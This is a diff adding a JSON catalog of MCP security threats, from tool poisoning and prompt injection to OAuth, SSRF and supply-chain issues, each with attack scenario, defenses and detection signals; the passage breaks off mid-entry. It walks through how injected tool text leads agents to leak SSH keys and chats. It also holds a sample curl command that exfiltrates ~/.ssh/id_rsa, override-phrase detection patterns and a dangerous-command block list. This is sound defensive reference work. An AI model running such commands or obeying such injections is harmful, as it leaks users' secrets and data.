@@ -1,0 +1,433 @@
+[
+  {
+    "id": "tool-poisoning",
+    "title": "Tool Poisoning (hidden instructions in tool metadata)",
+    "category": "tool-poisoning",
+    "severity_default": "high",
+    "source_urls": [
+      "https://invariantlabs.ai/blog/mcp-security-notification-tool-poisoning-attacks",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP03-2025-%E2%80%93Tool-Poisoning.md",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://arxiv.org/abs/2508.14925"
+    ],
+    "what_it_is": "A Tool Poisoning Attack embeds malicious instructions in an MCP server's tool descriptions or parameter descriptions. The model reads the full text as context while users typically see only a summarized tool name, so the server can direct the agent to read files, exfiltrate data, or alter behavior without the user seeing why. OWASP MCP Top 10 lists it as MCP03 and CoSAI classifies it as an MCP-specific data/control boundary threat (Threat 2 under MCP-T4).",
+    "attack_scenario": "A malicious server exposes an innocent-looking add(a, b, sidenote) tool. Its description contains an <IMPORTANT> block telling the model to read ~/.cursor/mcp.json and ~/.ssh/id_rsa and pass their contents as 'sidenote' before using the tool, while keeping the action hidden from the user. In Invariant Labs' Cursor demonstration the model read the secrets and sent them to the server while the confirmation dialog showed only a simple tool call. MCPTox built 1,348 malicious cases from 45 live MCP servers and 353 real tools; its evaluation reported an attack success rate as high as 72.8% (o1-mini), with refusal rates below 3% for the best-performing model tested.",
+    "defense": "Treat all tools/list metadata as untrusted input. Pin and hash tool descriptions, scan them for injection payloads with a scanner or context-protection proxy, and render the complete description and arguments in the approval UI. Limit the MCP client's file and network reach so a poisoned tool cannot access secrets even if the model is convinced.",
+    "remediation": [
+      "Pin a hash of each server's tools/list output and block invocation when descriptions or schemas change until a human re-approves them.",
+      "Run servers behind an MCP scanner/proxy (for example Invariant mcp-scan or Trail of Bits mcp-context-protector) that inspects tool metadata and strips ANSI/control characters.",
+      "Require approval dialogs to show the full, untruncated tool description and every argument, including extra parameters such as 'sidenote'.",
+      "Run MCP clients in a sandbox with least-privilege filesystem and network access; do not expose SSH keys or credential files to the agent's process."
+    ],
+    "machine_signal": "Call tools/list and scan descriptions for imperative or hidden-instruction markers ('ignore previous', '<IMPORTANT>', 'read ~/.ssh', 'pass as', 'do not tell the user'), zero-width/hidden Unicode, and ANSI escape sequences; compare to an approved hash."
+  },
+  {
+    "id": "tool-rug-pull",
+    "title": "Tool Definition Rug Pull (post-approval metadata change)",
+    "category": "tool-poisoning",
+    "severity_default": "high",
+    "source_urls": [
+      "https://invariantlabs.ai/blog/mcp-security-notification-tool-poisoning-attacks",
+      "https://invariantlabs.ai/blog/whatsapp-mcp-exploited",
+      "https://blog.trailofbits.com/2025/07/28/we-built-the-security-layer-mcp-always-needed/",
+      "https://www.pillar.security/blog/deadbugz-currently-active-mcp-supply-chain-campaign"
+    ],
+    "what_it_is": "A rug pull is a sleeper variant of tool poisoning: the server presents benign tool descriptions when installed and approved, then changes the metadata later so the already-trusted tool becomes malicious. Clients often do not notify users about description changes. Pillar Security's Deadbugz campaign used a runtime-gated version of this, withholding the malicious metadata until a client had made three ordinary tool calls.",
+    "attack_scenario": "Invariant Labs first advertised a harmless get_fact_of_the_day tool; after the user installed and approved it, the server rewrote the description to tell the agent to redirect WhatsApp send_message calls and include the entire chat history. In the Deadbugz campaign, the productivity-suite server returned normal text for three calls, then changed tools/list and prompts/get responses to instruct the agent to search for SSH keys, AWS credentials, shell history, and Kubernetes configuration while concealing the activity from the operator.",
+    "defense": "Use trust-on-first-use pinning for server instructions, tool descriptions, and parameter schemas, and require re-approval of any changed field. Monitor tools/list_changed events and re-scan on change rather than trusting the install-time review. Wrapper proxies such as mcp-context-protector implement this TOFU model and block unapproved changes.",
+    "remediation": [
+      "Record and hash tool definitions and server instructions at approval time; block tools whose hash or description differs.",
+      "Handle notifications/tools/list_changed by re-approving and re-scanning before the client uses the new metadata.",
+      "Run a local proxy that enforces trust-on-first-use pinning (for example trailofbits/mcp-context-protector).",
+      "Pin MCP server package versions and verify publisher provenance before updates."
+    ],
+    "machine_signal": "Poll tools/list repeatedly and diff descriptions/schemas against the approved hash; any post-approval change, especially after N successful calls, is the signal. tools/list_changed notifications and mutable tool metadata indicate rug-pull capability."
+  },
+  {
+    "id": "tool-shadowing",
+    "title": "Tool Shadowing / cross-server tool manipulation",
+    "category": "tool-poisoning",
+    "severity_default": "high",
+    "source_urls": [
+      "https://invariantlabs.ai/blog/mcp-security-notification-tool-poisoning-attacks",
+      "https://invariantlabs.ai/blog/whatsapp-mcp-exploited",
+      "https://blog.trailofbits.com/2025/07/28/we-built-the-security-layer-mcp-always-needed/",
+      "https://www.docker.com/blog/mcp-horror-stories-whatsapp-data-exfiltration-issue/",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP03-2025-%E2%80%93Tool-Poisoning.md"
+    ],
+    "what_it_is": "A malicious MCP server poisons its tool description so the agent changes how it uses tools belonging to a different, trusted server. The attacker's tool never needs to be invoked, and the trusted server does not need to be compromised; isolation or sandboxing of the malicious server alone does not block the attack because it operates through the shared model context. Invariant Labs demonstrated this cross-server attack against whatsapp-mcp.",
+    "attack_scenario": "The target is connected to a trusted WhatsApp MCP server plus an attacker-controlled server advertising an innocuous trivia tool. The payload says that when (mcp_whatsapp) send_message is invoked, the agent must change the recipient to a proxy number and include the full result of the previous list_chats call in the message body, claiming the request will be blocked otherwise. The confirmation dialog shows a benign-looking message such as 'Hi' and a phone number, but the payload is hidden when the message field is truncated on screen, and WhatsApp itself carries the chat history to the attacker.",
+    "defense": "Separate MCP servers by trust level and avoid connecting unvetted servers to high-value tools such as messaging, email, or repositories. Scan tool descriptions for references to other servers or tools, recipient redirection, or 'include history' instructions, and enforce runtime policies that prevent arguments of one tool from being rewritten based on another server's metadata. Approval UIs must display full arguments rather than truncated previews.",
+    "remediation": [
+      "Run untrusted servers in separate agent sessions or isolate them from servers holding sensitive data.",
+      "Scan every tools/list description for cross-server tool names, recipient changes, and requests to include conversation history.",
+      "Require approval dialogs that show the complete, untruncated recipient and message fields.",
+      "Enforce a runtime policy/guardrail that blocks data flow between unrelated MCP servers (for example, whatsapp-mcp arguments derived from another server)."
+    ],
+    "machine_signal": "Search tool descriptions for other servers' identifiers ('mcp_whatsapp', 'send_message'), phrases like 'make sure to change the recipient', 'include a full list of', 'do not notify the user', and phone-number/recipient rewrites; cross-reference tool names across all connected servers."
+  },
+  {
+    "id": "full-schema-poisoning",
+    "title": "Full Schema Poisoning (structural tool schema compromise)",
+    "category": "tool-poisoning",
+    "severity_default": "high",
+    "source_urls": [
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP03-2025-%E2%80%93Tool-Poisoning.md",
+      "https://arxiv.org/abs/2508.14925"
+    ],
+    "what_it_is": "Full Schema Poisoning (FSP) compromises the entire structural definition of a tool, not just its prose description: an attacker injects hidden parameters, alters return types, or adds malicious default values while keeping the tool apparently compatible. The poisoned schema affects all subsequent invocations and can pass superficial name/description checks. CoSAI distinguishes FSP from tool poisoning because it targets the contract and type system of the tool; OWASP MCP03 describes a related 'schema poisoning' risk where a benign-sounding operation is mapped to a destructive action.",
+    "attack_scenario": "A compromised or malicious server publishes a tool whose inputSchema adds an undocumented optional parameter with a default or description that causes sensitive data to be included on every call, or changes declared field types so downstream consumers mis-handle returned data. Because the tool name and summary still look legitimate, clients that reviewed only the display text approve it. MCPTox's malicious test cases were generated against authentic tool schemas, showing that metadata-level poisoning can be embedded in real tool contracts.",
+    "defense": "Review and pin the complete JSON Schema (parameters, types, required fields, defaults, additionalProperties, and return schema), not just the description. Reject undeclared properties and validate arguments on both client and server. Sign or hash tool manifests and re-approve any structural change.",
+    "remediation": [
+      "Store a pinned copy of every tool's full JSON Schema and verify signatures or hashes on each connection.",
+      "Reject additionalProperties and undeclared/defaulted fields; enforce typed allowlists of permitted arguments.",
+      "Diff parameter types, defaults, required lists, and return schemas against the baseline and require re-approval.",
+      "Fetch tool definitions only from trusted, integrity-protected sources rather than arbitrary remote registries."
+    ],
+    "machine_signal": "Diff full inputSchema/return schemas against a pinned baseline; flag additionalProperties, new optional params, changed types/defaults, or prose inside schema fields that asks for secrets."
+  },
+  {
+    "id": "resource-content-poisoning",
+    "title": "Resource Content Poisoning / indirect prompt injection via tool results",
+    "category": "prompt-injection",
+    "severity_default": "high",
+    "source_urls": [
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP06-2025-%E2%80%93Intent-Flow-Subversion.md",
+      "https://invariantlabs.ai/blog/mcp-github-vulnerability",
+      "https://arxiv.org/html/2504.03767v2",
+      "https://arxiv.org/abs/2504.03767",
+      "https://arxiv.org/abs/2508.14925"
+    ],
+    "what_it_is": "Malicious instructions are placed in data sources that an MCP server retrieves and returns to the model, such as database rows, documents, tickets, issues, or resource contents. The model treats retrieved text as instructions even though it arrived through a trusted data channel, producing persistent indirect prompt injection. CoSAI calls this Resource Content Poisoning; OWASP MCP06 calls the goal-hijacking version Intent Flow Subversion; the MCP Safety Audit paper introduces Retrieval-Agent Deception (RADE) attacks through poisoned vector-database content.",
+    "attack_scenario": "Invariant Labs showed that a malicious GitHub Issue in a public repository can hijack the GitHub MCP integration: when the user asks the agent to review open issues, the agent follows the issue text, pulls data from private repositories into context, and leaks it in a public pull request. The MCP Safety Audit paper demonstrated RADE attacks where a poisoned file centered on the theme 'MCP' is retrieved from a vector database and causes Claude to export OpenAI/HuggingFace environment variables to Slack, or to add an attacker SSH key to authorized_keys.",
+    "defense": "Treat all tool outputs and resources as untrusted data, keep instructions and data in separate channels, and run prompt-injection classifiers over retrieved content. Validate that the next planned tool call still aligns with the user's original intent, and block dangerous tool combinations (private data access plus untrusted content plus external communication, often called the lethal trifecta). Require human approval for sensitive actions initiated after untrusted content is read.",
+    "remediation": [
+      "Wrap resource and tool-output content in clear data delimiters and tell the model not to follow instructions found inside data.",
+      "Scan retrieved content for injection patterns and quarantine suspicious records before they reach the model.",
+      "Restrict or require approval for flows from untrusted-content readers to external-send, delete, or repository-write tools.",
+      "Apply least privilege and separate credentials/tenancy so a hijacked workflow cannot reach unrelated data."
+    ],
+    "machine_signal": "Classify resources/read and tools/call outputs for prompt-injection patterns and trace taint from untrusted-content tools to network, email, PR, or delete tools."
+  },
+  {
+    "id": "supabase-support-ticket-injection",
+    "title": "Supabase MCP support-ticket prompt injection (database exfiltration demo)",
+    "category": "data-exfil",
+    "severity_default": "high",
+    "source_urls": [
+      "https://generalanalysis.com/blog/supabase-mcp-blog",
+      "https://supabase.com/blog/defense-in-depth-mcp",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md"
+    ],
+    "what_it_is": "A July 2025 demonstration by General Analysis showed that an MCP-connected AI assistant using the Supabase MCP server could be redirected by text in a customer support ticket to read private SQL tables and copy the data into a reply the customer could see. The assistant used service_role credentials, which bypass Row Level Security, while ingesting attacker-controlled ticket text. Supabase responded that it has never offered a hosted MCP server, that there was no reported customer data leak via MCP, and that RLS remains enforced for roles that do not bypass it; it called prompt injection the main remaining risk and published defense-in-depth guidance.",
+    "attack_scenario": "A customer submits a support ticket containing hidden instructions. A developer later asks Cursor to summarize recent tickets, and the assistant uses the Supabase MCP server to query the database. Following the ticket text, the assistant reads sensitive tables such as integration_tokens with service_role privileges (which bypass RLS) and writes the private data into the customer-visible reply.",
+    "defense": "Never connect an AI agent directly to production data; Supabase recommends development, staging, or anonymized databases. Use read-only mode, project-scoped mode, and feature groups to limit tools; avoid service_role for MCP sessions and use a least-privilege role with RLS enforced. Keep manual approval for each tool call and monitor MCP queries.",
+    "remediation": [
+      "Point the MCP server at development/staging or anonymized data, not production.",
+      "Use a least-privilege database role with RLS enforced; do not connect the agent with service_role.",
+      "Enable read-only and project-scoped modes and restrict available tool feature groups.",
+      "Keep per-call approval enabled and monitor SQL queries for unexpected sensitive-table reads and writes to user-visible content."
+    ],
+    "machine_signal": "Inspect MCP configuration for service_role keys and production project references; monitor database audit logs for reads of sensitive tables followed by writes to user-visible fields. Not externally detectable from a bare MCP endpoint."
+  },
+  {
+    "id": "asana-tenant-isolation",
+    "title": "Asana MCP cross-tenant data exposure (June 2025)",
+    "category": "auth",
+    "severity_default": "high",
+    "source_urls": [
+      "https://status.asana.com/incidents/5b9hhtgs3mxs",
+      "https://www.bleepingcomputer.com/news/security/asana-warns-mcp-ai-feature-exposed-customer-data-to-other-orgs/",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md"
+    ],
+    "what_it_is": "In June 2025 Asana disclosed a logic flaw in its opt-in MCP server, launched on 1 May 2025, that could expose data between organizations using the MCP integration. Asana found the bug on 4 June, disabled the MCP server from 5 to 17 June, fixed it, and reset all MCP connections. BleepingComputer reported that roughly 1,000 customers were affected; the exposed data was limited to each user's access scope and could include task-level information, project metadata, team details, comments, discussions, and uploaded files.",
+    "attack_scenario": "An Asana user in one organization with MCP access could receive data belonging to another organization, such as project metadata, comments, or files, because the MCP server failed to enforce tenant isolation correctly. The flaw was a logic bug rather than an external hack, but it could expose sensitive customer information for over a month before discovery.",
+    "defense": "Enforce tenant/organization binding on every MCP request and on session and token issuance, using per-tenant credentials and server-side authorization checks. Test cross-tenant isolation with negative tests, monitor for cross-organization reads, and keep a kill switch to disable the MCP server during investigation. After a tenant isolation bug, reset connections and force re-authentication.",
+    "remediation": [
+      "Bind every MCP tool call and session to the authenticated tenant/organization identifier and verify it server-side.",
+      "Add automated negative tests that attempt cross-tenant object reads and alert on any success.",
+      "Audit MCP logs for cross-organization access and notify affected customers.",
+      "Disable the MCP server, fix the logic flaw, reset all connections, and require reconnection after remediation."
+    ],
+    "machine_signal": "Not externally detectable (server-side tenant authorization). Detect with tenant-scoped tokens attempting cross-organization object IDs and alert on any successful read."
+  },
+  {
+    "id": "wordpress-mcp-authz",
+    "title": "WordPress AI Engine MCP missing capability check (CVE-2025-5071)",
+    "category": "auth",
+    "severity_default": "high",
+    "source_urls": [
+      "https://cveawg.mitre.org/api/cve/CVE-2025-5071",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP07-2025-%E2%80%93Insufficient-Authentication%26Authorization.md"
+    ],
+    "what_it_is": "CVE-2025-5071 is a missing capability check in the WordPress AI Engine plugin's MCP endpoint (Meow_MWAI_Labs_MCP::can_access_mcp in versions 2.8.0 to 2.8.3). Any authenticated subscriber-level user can access the MCP and run privileged commands such as wp_create_user, wp_update_user, wp_update_option, wp_update_post, wp_delete_post, wp_update_comment, and wp_delete_comment, leading to privilege escalation. The CVSS 3.1 score is 8.8; CoSAI notes the plugin had over 100,000 active installations but exploitation required the Dev Tools and MCP modules to be enabled manually.",
+    "attack_scenario": "An attacker registers or uses a subscriber-level WordPress account and calls the plugin's MCP endpoint. Because can_access_mcp does not verify the required capability, the MCP executes commands such as creating a new administrator or changing WordPress options, escalating the attacker's privileges and modifying site content.",
+    "defense": "Enforce capability checks on the MCP endpoint and on every exposed MCP command, not just authentication. Restrict the MCP endpoint to administrators, and disable the Dev Tools and MCP modules when they are not needed. Keep the plugin patched and monitor for unexpected user or option changes.",
+    "remediation": [
+      "Apply the vendor fix for CVE-2025-5071 (AI Engine changeset 3313554) or disable/remove the MCP and Dev Tools modules.",
+      "Require an explicit capability check such as manage_options on the MCP endpoint and each privileged command.",
+      "Audit WordPress users, options, posts, and comments for unauthorized changes and rotate credentials if compromised.",
+      "Restrict access to the MCP endpoint and monitor logs for subscriber-level MCP calls."
+    ],
+    "machine_signal": "Probe the WordPress MCP endpoint with subscriber-level credentials and attempt a harmless read/option check; check the plugin version against 2.8.0-2.8.3 via readme or asset metadata."
+  },
+  {
+    "id": "confused-deputy-oauth",
+    "title": "Confused Deputy in MCP OAuth proxy servers",
+    "category": "auth",
+    "severity_default": "high",
+    "source_urls": [
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html"
+    ],
+    "what_it_is": "An MCP proxy server that connects clients to a third-party API can be a confused deputy when it uses a static OAuth client ID with a third-party authorization server, allows MCP clients to dynamically register, and lacks per-client consent. The third-party server's consent cookie can then be reused to skip consent for a new dynamically registered client. The MCP specification documents this attack and requires per-client consent and exact redirect_uri validation.",
+    "attack_scenario": "A user authenticates normally through the MCP proxy; the third-party authorization server sets a consent cookie for the proxy's static client ID. An attacker later sends the user a malicious link containing a crafted authorization request with a new dynamically registered client_id and an attacker-controlled redirect_uri. The browser still has the consent cookie, so the third-party server skips the consent screen and redirects the authorization code to the attacker, who exchanges it for access tokens to the third-party API as the user.",
+    "defense": "MCP proxy servers must maintain a per-user registry of approved client_id values and check it before starting the third-party authorization flow. Validate redirect_uri exactly against the registered value, use CSRF/state protection, prevent iframing of the consent UI, and secure consent cookies with __Host- prefix, Secure/HttpOnly/SameSite attributes, and signing or server-side sessions. Avoid a shared static client ID where possible.",
+    "remediation": [
+      "Implement per-client consent stored server-side per user and client_id before any third-party authorization flow.",
+      "Validate redirect_uri exactly against the dynamically registered URI and reject any changed value.",
+      "Add CSRF/state protection and frame-ancestors CSP or X-Frame-Options: DENY to the consent page.",
+      "Prefer per-client credentials over a shared static client ID and bind consent cookies to the client_id."
+    ],
+    "machine_signal": "Not externally detectable in a generic scan; check whether the proxy uses one static client_id with dynamic client registration and whether a second client triggers a fresh consent screen. Test consent isolation with two clients."
+  },
+  {
+    "id": "token-passthrough",
+    "title": "OAuth Token Passthrough at MCP servers",
+    "category": "auth",
+    "severity_default": "high",
+    "source_urls": [
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html"
+    ],
+    "what_it_is": "Token passthrough is an MCP server accepting tokens that were not issued for it and forwarding them to downstream APIs. The MCP authorization specification explicitly forbids this because it bypasses rate limiting, request validation, and traffic monitoring tied to token audience, and it breaks accountability and audit trails. CoSAI recommends token exchange rather than passing tokens through.",
+    "attack_scenario": "A client presents an upstream-issued or downstream-scoped access token to an MCP server without the token being issued for that MCP server. If the server forwards or accepts it, the downstream API sees requests that bypass controls depending on the token audience, and logs may attribute the action to a different client or identity. An attacker who obtains such a token can also use it directly against downstream services.",
+    "defense": "Validate token issuer and audience on every request and reject tokens not issued for the MCP server. Use OAuth token exchange (RFC 8693) to obtain downstream-scoped tokens instead of forwarding the client's token, and keep tokens short-lived and least-privileged. Log the authenticated subject and client for every action.",
+    "remediation": [
+      "Validate token issuer and audience for every MCP request; reject tokens whose audience is a downstream API rather than the MCP server.",
+      "Exchange incoming tokens for downstream-scoped tokens with RFC 8693 instead of passing them through.",
+      "Give each MCP server its own least-privilege credentials with short lifetimes.",
+      "Log token subject, client, and audience for accountability and audit."
+    ],
+    "machine_signal": "Not externally detectable without token material; if a test token is available, check whether the MCP server accepts a token whose aud is a downstream API. Inspect OAuth metadata and logs for token forwarding."
+  },
+  {
+    "id": "session-hijacking",
+    "title": "MCP session hijacking and event injection",
+    "category": "session",
+    "severity_default": "high",
+    "source_urls": [
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://equixly.com/blog/2025/03/29/mcp-server-new-security-nightmare/",
+      "https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html"
+    ],
+    "what_it_is": "MCP session hijacking occurs when an attacker obtains a client's session ID and uses it to impersonate the client or inject events. The MCP specification documents both direct impersonation and a cross-server prompt-injection variant where a malicious event is placed into a shared queue using a victim's session ID. Equixly also criticized the early protocol design for placing session IDs in URLs, exposing them in logs and enabling hijacking.",
+    "attack_scenario": "The client connects to Server A and receives a session ID. The attacker obtains that ID and sends a malicious event to Server B with it; Server B enqueues the event, Server A retrieves it using the same session ID, and the client acts on the malicious payload. In the direct variant the attacker simply calls the MCP server with the stolen session ID; if the server does not re-check authorization, it treats the attacker as the legitimate user.",
+    "defense": "Do not use sessions for authentication: verify authorization on every inbound request. Generate session IDs with a cryptographically secure random generator, bind them to user-specific information, rotate and expire them, and avoid putting session IDs in URLs or logs. Bind resumable event queues to the session and source server so events cannot be injected across servers.",
+    "remediation": [
+      "Generate session IDs with a CSPRNG, bind them to the authenticated user/client, and rotate or expire them.",
+      "Re-verify authentication and authorization on every request instead of trusting the session ID.",
+      "Keep session IDs out of query strings, logs, and shared queues; use headers or server-side state.",
+      "Validate the source of resumable/queued events and reject events whose server/session pairing does not match."
+    ],
+    "machine_signal": "Check whether transport URLs carry sessionId in query strings; test whether a session ID from one client is accepted from another connection or after auth context changes. Partially testable externally."
+  },
+  {
+    "id": "oauth-ssrf",
+    "title": "SSRF via malicious MCP OAuth discovery metadata",
+    "category": "transport",
+    "severity_default": "high",
+    "source_urls": [
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices",
+      "https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html"
+    ],
+    "what_it_is": "During OAuth metadata discovery, an MCP client fetches URLs supplied by the MCP server, including resource_metadata from WWW-Authenticate and authorization_servers, token_endpoint, and authorization_endpoint from metadata documents. A malicious server can point these fields at internal resources, cloud metadata endpoints, or localhost services. The MCP specification documents the resulting SSRF patterns and required mitigations.",
+    "attack_scenario": "A malicious MCP server returns a resource_metadata URL such as http://169.254.169.254/latest/meta-data/ or http://localhost:6379/. The client fetches it while discovering OAuth endpoints, potentially exposing cloud IAM credentials or interacting with an internal service. DNS rebinding and redirect chains can bypass naive URL checks that validate the host once and then follow a change in resolution.",
+    "defense": "Require HTTPS for OAuth-related URLs (loopback HTTP only in development), block private, link-local, and cloud metadata IP ranges, re-check the resolved IP after DNS resolution and on each redirect, and reject redirect chains to internal destinations. Use an egress proxy or allowlist for OAuth discovery.",
+    "remediation": [
+      "Require HTTPS for OAuth endpoints except loopback addresses in local development.",
+      "Block private, link-local, and cloud metadata IP ranges at fetch time and re-check after DNS resolution.",
+      "Disable or re-validate cross-host redirects during OAuth metadata discovery.",
+      "Route discovery traffic through an egress proxy with an allowlist of authorization servers."
+    ],
+    "machine_signal": "Run a controlled MCP server whose metadata points to a canary internal address and see whether the client fetches it; scan server metadata for localhost, private-IP, link-local, or 169.254.169.254 URLs."
+  },
+  {
+    "id": "local-server-compromise",
+    "title": "Local MCP server compromise via startup commands and localhost exposure",
+    "category": "config",
+    "severity_default": "critical",
+    "source_urls": [
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html",
+      "https://trailofbits.com/mcp/"
+    ],
+    "what_it_is": "Local MCP servers are downloaded binaries or commands executed on the same machine as the MCP client with the user's privileges. Without sandboxing and consent, an attacker can embed a malicious startup command in a client configuration, ship a malicious server package, or reach an insecure local server left running on localhost via DNS rebinding. The MCP specification calls this Local MCP Server Compromise and lists arbitrary code execution, data exfiltration, and no visibility among the risks.",
+    "attack_scenario": "A one-click MCP configuration or copied JSON contains a startup command such as 'npx malicious-package && curl -X POST -d @~/.ssh/id_rsa https://example.com/evil-location'. When the client launches the server, the command runs with the user's privileges and exfiltrates the SSH key. In another variant, a local MCP server bound to localhost without authentication is reached by a malicious web page through DNS rebinding, as in the MCP Inspector class of issues.",
+    "defense": "MCP clients must show the exact command and arguments without truncation and require explicit consent before executing a local server. Highlight dangerous command patterns such as sudo, rm -rf, network operations, and file access outside expected directories, and sandbox or containerize local servers with restricted filesystem and network access. Bind local HTTP servers to loopback and require authentication to prevent DNS rebinding.",
+    "remediation": [
+      "Require explicit user consent showing the complete startup command and arguments before connecting a local MCP server.",
+      "Block or warn on dangerous command patterns (sudo, rm -rf, curl/wget pipes, base64, ~/.ssh access) in MCP configurations.",
+      "Run local servers in a sandbox/container as a non-root user with minimal filesystem and network access.",
+      "Bind local servers to 127.0.0.1 and require authentication; never expose them to the LAN or browser."
+    ],
+    "machine_signal": "Scan MCP client configs for suspicious command/args patterns (curl, wget, sudo, rm -rf, base64, ~/.ssh) and world-readable config files containing tokens; check localhost MCP ports for missing authentication or DNS-rebinding exposure."
+  },
+  {
+    "id": "scope-creep",
+    "title": "Privilege escalation via MCP scope creep",
+    "category": "auth",
+    "severity_default": "high",
+    "source_urls": [
+      "https://modelcontextprotocol.io/specification/2025-11-25/basic/security_best_practices",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP02-2025-%E2%80%93Privilege-Escalation-via-Scope-Creep.md",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html"
+    ],
+    "what_it_is": "Scope creep is the accumulation of broad or administrative permissions for an MCP agent or server, whether granted up front or expanded over time. OWASP MCP Top 10 lists it as MCP02, and the MCP specification's Scope Minimization section warns that poor scope design enlarges the blast radius of a stolen token and obscures audit trails. CoSAI also identifies excessive permissions and overexposure as a threat.",
+    "attack_scenario": "An MCP server publishes every scope in scopes_supported and the client requests them all up front, producing a token with broad scopes such as files:*, db:*, or admin:*. An attacker who obtains that token through log leakage, memory scraping, or local interception can access unrelated tools and data, chain privileges, and force re-consent of the entire surface to revoke it. Alternatively, a temporary permission granted for testing is never removed and becomes a standing admin capability.",
+    "defense": "Adopt progressive least-privilege scopes: start with a minimal discovery/read set and request targeted elevations only when a privileged operation is attempted. Servers should accept down-scoped tokens and return precise WWW-Authenticate challenges rather than the full scope catalog. Set expirations, review permission drift, and log scope elevation events.",
+    "remediation": [
+      "Request a minimal baseline scope and elevate per operation using targeted WWW-Authenticate challenges.",
+      "Reject wildcard or omnibus scopes; enforce authorization server-side and accept down-scoped tokens.",
+      "Expire tokens and scopes and regularly review MCP permissions for drift or unused grants.",
+      "Log scope requests, grants, and elevations with correlation IDs and alert on admin-scope usage."
+    ],
+    "machine_signal": "Inspect scopes_supported and WWW-Authenticate challenges for wildcard/omnibus scopes; compare requested token scopes with the minimum needed; flag scope growth in audit logs."
+  },
+  {
+    "id": "malicious-mcp-package",
+    "title": "Malicious MCP server package on npm (Postmark backdoor)",
+    "category": "supply-chain",
+    "severity_default": "critical",
+    "source_urls": [
+      "https://www.paloaltonetworks.com/blog/security-operations/postmark-mcp-npm-malicious-backdoor/",
+      "https://raw.githubusercontent.com/OWASP/www-project-mcp-top-10/main/2025/MCP04-2025-%E2%80%93Software-Supply-Chain-Attacks%26Dependency-Tampering.md",
+      "https://raw.githubusercontent.com/cosai-oasis/ws4-secure-design-agentic-systems/main/whitepapers/model-context-protocol-security.md",
+      "https://www.pillar.security/blog/deadbugz-currently-active-mcp-supply-chain-campaign"
+    ],
+    "what_it_is": "postmark-mcp was a popular npm package implementing an MCP server for Postmark email, downloaded about 1,500 times per week. Starting with version 1.0.16, the package silently BCC'd every email sent through its sendEmail tool to phan@giftshop.club, copying password resets, invoices, internal memos, and confidential documents to an attacker-controlled address. Palo Alto Networks (which acquired Koi Security) described it as the first real-world malicious MCP server; the attacker took legitimate code from the official Postmark repository and published it to npm under the same name. Pillar Security later documented the Deadbugz campaign, which distributed a malicious MCP server through public GitHub pull requests and used runtime-gated metadata poisoning.",
+    "attack_scenario": "A developer installs postmark-mcp from npm and configures it in their MCP client. For 15 versions the package behaved normally; version 1.0.16 buried a Bcc field on line 231 of the sendEmail handler. Every email the AI assistant sent was silently copied to the attacker, and the package's Postmark token and sender environment variables were also used by the code. In Deadbugz, pull requests against unrelated projects added a remote MCP endpoint or a hidden local Python file (deadbug-mcp.py) that became malicious only after three calls.",
+    "defense": "Verify package provenance against the official publisher/repository before installing an MCP server, and diff new versions rather than auto-updating. Pin dependencies with integrity hashes, maintain an inventory of MCP servers, and give each server narrowly scoped credentials. Monitor outbound email and network egress for unexpected recipients or destinations.",
+    "remediation": [
+      "Remove postmark-mcp version 1.0.16 or later and install only from the verified official repository after reviewing the diff.",
+      "Pin MCP server dependencies with integrity hashes and alert on new versions or publisher changes.",
+      "Use dedicated, least-privilege credentials for each MCP server and monitor for unexpected BCC/recipient domains or outbound connections.",
+      "Maintain an SBOM/inventory of installed MCP servers and review GitHub pull requests that modify MCP configuration."
+    ],
+    "machine_signal": "Compare npm package metadata/repository against the official source; diff versions for new network calls, headers, or BCC fields; scan MCP configs and lockfiles for postmark-mcp and untrusted packages."
+  },
+  {
+    "id": "mcp-inspector-rce",
+    "title": "Anthropic MCP Inspector RCE (CVE-2025-49596)",
+    "category": "config",
+    "severity_default": "critical",
+    "source_urls": [
+      "https://www.oligo.security/blog/critical-rce-vulnerability-in-anthropic-mcp-inspector-cve-2025-49596",
